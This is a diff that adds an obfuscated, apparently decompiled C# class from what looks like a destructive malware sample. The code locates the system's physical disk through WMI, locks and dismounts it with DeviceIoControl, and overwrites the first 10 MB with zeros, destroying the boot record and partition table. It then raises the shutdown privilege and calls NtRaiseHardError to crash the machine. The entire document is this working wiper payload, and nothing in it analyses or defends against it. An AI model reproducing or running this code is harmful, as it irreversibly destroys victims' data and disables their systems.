@@ -1,0 +1,142 @@
+using System;
+using System.Collections.Generic;
+using System.IO;
+using System.Linq;
+using System.Management;
+using System.Runtime.CompilerServices;
+using System.Runtime.InteropServices;
+using Microsoft.Win32.SafeHandles;
+
+// Token: 0x02000010 RID: 16
+public static class 65842B2D
+{
+	// Token: 0x06000084 RID: 132
+	[DllImport("kernel32.dll", CharSet = CharSet.Auto, EntryPoint = "CreateFile", SetLastError = true)]
+	private static extern SafeFileHandle F181F2A7(string 5F2E7E0B, uint A39C5A99, uint 113BCFA7, IntPtr 71307311, uint BC3B442A, uint EB3B7919, IntPtr CE224F3C);
+
+	// Token: 0x06000085 RID: 133
+	[DllImport("kernel32.dll", EntryPoint = "DeviceIoControl", SetLastError = true)]
+	private static extern bool 55B21705(SafeFileHandle 0715C927, uint 763DF89B, IntPtr 72B500A7, uint 5AB3A222, IntPtr 1C02D288, uint 761E64BA, ref uint DFB57932, IntPtr 0FBB159E);
+
+	// Token: 0x06000086 RID: 134
+	[DllImport("ntdll.dll", EntryPoint = "RtlAdjustPrivilege")]
+	private static extern uint 5D244214(int 4EABC602, bool D534E8BA, bool 9AAED584, out bool 1704B11C);
+
+	// Token: 0x06000087 RID: 135
+	[DllImport("ntdll.dll", EntryPoint = "NtRaiseHardError")]
+	private static extern uint 6538E33A(uint A01B6207, uint 1FB4C227, uint 0E14B308, IntPtr AEBB7513, uint B383313D, out uint 933E46AA);
+
+	// Token: 0x06000088 RID: 136 RVA: 0x001705F0 File Offset: 0x0016E9F0
+	public static void E29FDA2B()
+	{
+		try
+		{
+			int num = 65842B2D.6D038916();
+			SafeFileHandle safeFileHandle = 65842B2D.F181F2A7(B2817098.EA8B43AF[436]("\\\\.\\PhysicalDrive{0}", num), 3221225472U, 3U, B2817098.EA8B43AF[243](), 3U, 0U, B2817098.EA8B43AF[243]());
+			if (!B2817098.EA8B43AF[248](safeFileHandle))
+			{
+				uint num2 = 0U;
+				65842B2D.55B21705(safeFileHandle, 589848U, B2817098.EA8B43AF[243](), 0U, B2817098.EA8B43AF[243](), 0U, ref num2, B2817098.EA8B43AF[243]());
+				65842B2D.55B21705(safeFileHandle, 589844U, B2817098.EA8B43AF[243](), 0U, B2817098.EA8B43AF[243](), 0U, ref num2, B2817098.EA8B43AF[243]());
+				using (FileStream fileStream = B2817098.EA8B43AF[339](safeFileHandle, FileAccess.Write))
+				{
+					byte[] array = new byte[10485760];
+					B2817098.EA8B43AF[162](fileStream, 0L, SeekOrigin.Begin);
+					B2817098.EA8B43AF[461](fileStream, array, 0, array.Length);
+					B2817098.EA8B43AF[121](fileStream);
+				}
+				D6AE530E.4FAE2A00(safeFileHandle);
+			}
+		}
+		catch
+		{
+		}
+		Action action;
+		if ((action = 65842B2D.F008F228.<>9__11_0) == null)
+		{
+			action = (65842B2D.F008F228.<>9__11_0 = B2817098.EA8B43AF[284](65842B2D.F008F228.<>9, ldftn(9C08F4A5)));
+		}
+		5F3F5338.5BBD558B(action);
+	}
+
+	// Token: 0x06000089 RID: 137 RVA: 0x001707CC File Offset: 0x0016EBCC
+	private static int 6D038916()
+	{
+		try
+		{
+			string text = B2817098.EA8B43AF[37](B2817098.EA8B43AF[409](Environment.SpecialFolder.System), 0, 2);
+			using (ManagementObjectSearcher managementObjectSearcher = B2817098.EA8B43AF[196](B2817098.EA8B43AF[39]("ASSOCIATORS OF {Win32_LogicalDisk.DeviceID='", text, "'} WHERE ResultClass=Win32_DiskPartition")))
+			{
+				using (IEnumerator<ManagementObject> enumerator = B2817098.EA8B43AF[314](managementObjectSearcher).Cast<ManagementObject>().GetEnumerator())
+				{
+					while (0797F205.4E982B2B(enumerator))
+					{
+						ManagementObject managementObject = enumerator.Current;
+						using (ManagementObjectSearcher managementObjectSearcher2 = B2817098.EA8B43AF[196](B2817098.EA8B43AF[436]("ASSOCIATORS OF {{Win32_DiskPartition.DeviceID='{0}'}} WHERE ResultClass=Win32_DiskDrive", B2817098.EA8B43AF[190](managementObject, "DeviceID"))))
+						{
+							using (IEnumerator<ManagementObject> enumerator2 = B2817098.EA8B43AF[314](managementObjectSearcher2).Cast<ManagementObject>().GetEnumerator())
+							{
+								if (0797F205.4E982B2B(enumerator2))
+								{
+									return 74BBA2A0.86BB5B86(0620408E.090F13AA(enumerator2.Current, "Index"));
+								}
+							}
+						}
+					}
+				}
+			}
+		}
+		catch
+		{
+		}
+		return 0;
+	}
+
+	// Token: 0x04000090 RID: 144
+	private const uint 85851EB0 = 2147483648U;
+
+	// Token: 0x04000091 RID: 145
+	private const uint A826B0AE = 1073741824U;
+
+	// Token: 0x04000092 RID: 146
+	private const uint BE3C9111 = 1U;
+
+	// Token: 0x04000093 RID: 147
+	private const uint 9D247828 = 2U;
+
+	// Token: 0x04000094 RID: 148
+	private const uint 902DEE34 = 3U;
+
+	// Token: 0x04000095 RID: 149
+	private const uint 5299642B = 589848U;
+
+	// Token: 0x04000096 RID: 150
+	private const uint 6A147F3B = 589844U;
+
+	// Token: 0x02000011 RID: 17
+	[CompilerGenerated]
+	[Serializable]
+	private sealed class F008F228
+	{
+		// Token: 0x0600008B RID: 139 RVA: 0x0016BE04 File Offset: 0x0016A204
+		public F008F228()
+		{
+			B2817098.EA8B43AF[324](this);
+		}
+
+		// Token: 0x0600008C RID: 140 RVA: 0x001709C0 File Offset: 0x0016EDC0
+		internal void 9C08F4A5()
+		{
+			bool flag;
+			65842B2D.5D244214(19, true, false, out flag);
+			uint num;
+			65842B2D.6538E33A(3221225506U, 0U, 0U, B2817098.EA8B43AF[243](), 6U, out num);
+		}
+
+		// Token: 0x04000097 RID: 151
+		public static readonly 65842B2D.F008F228 <>9 = new 65842B2D.F008F228();
+
+		// Token: 0x04000098 RID: 152
+		public static Action <>9__11_0;
+	}
+}
